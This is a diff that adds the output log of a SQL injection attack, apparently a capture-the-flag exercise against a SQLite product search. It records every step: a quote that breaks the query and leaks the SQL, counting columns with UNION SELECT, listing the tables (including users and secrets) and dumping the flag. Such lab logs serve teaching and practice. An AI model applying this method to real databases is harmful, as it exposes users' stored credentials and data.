@@ -1,0 +1,16 @@
+[*] Baseline: normal search
+    q=wid: (200, {'results': [[1, 'widget', 9.99]]})
+[*] Single quote breaks the query -> injectable, and the error leaks the SQL
+    q=': (500, {'error': 'unrecognized token: "\'"', 'query': "SELECT id, name, price FROM products WHERE name LIKE '%'%'"})
+[*] Find column count: UNION SELECT with 1,2,3... until no error
+    1 column(s) -> 500
+    2 column(s) -> 500
+    3 column(s) -> 200
+[*] Enumerate tables (SQLite keeps them in sqlite_master)
+    table: [1, 'products', 'CREATE TABLE products(id INTEGER, name TEXT, price REAL)']
+    table: [1, 'secrets', 'CREATE TABLE secrets(id INTEGER, flag TEXT)']
+    table: [1, 'users', 'CREATE TABLE users(id INTEGER, username TEXT, password TEXT)']
+    table: [1, 'vault', 'CREATE TABLE vault(id INTEGER, secret TEXT)']
+[*] Dump the secrets table
+    rows: {'results': [[1, 'FLAG{union_select_all_the_things}', None]]}
+[+] FLAG: FLAG{union_select_all_the_things}
